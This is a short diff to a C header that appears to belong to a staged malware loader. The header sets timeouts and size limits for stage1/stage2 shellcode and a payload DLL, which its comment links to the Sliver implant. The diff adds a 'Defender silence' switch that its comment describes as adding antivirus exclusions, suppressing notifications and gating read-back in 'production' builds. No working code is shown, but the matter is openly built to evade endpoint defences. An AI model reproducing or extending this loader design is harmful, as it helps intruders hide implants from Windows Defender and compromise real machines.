@@ -47,6 +47,10 @@
 #define RBH_HANDOFF_SLOT_OFFSET 0x18   // e_res[0] — 8 writable bytes
 
 #define RBH_HTTP_CONNECT_TIMEOUT_MS 10000
+// Defender silence: 1 = production (exclusions + notification suppress + the
+// read-back gate). 0 = observation build for AV testing: no exclusions, no
+// suppress, no gate. Never ship a 0.
+#define RBH_DEFENDER_SILENCE 1
 #define RBH_HTTP_IO_TIMEOUT_MS 30000
 #define RBH_MAX_STAGE_BYTES (96u * 1024u * 1024u)   // stage1/stage2 shellcode
 #define RBH_MAX_DLL_BYTES   (128u * 1024u * 1024u)  // payload dll (sliver is fat)
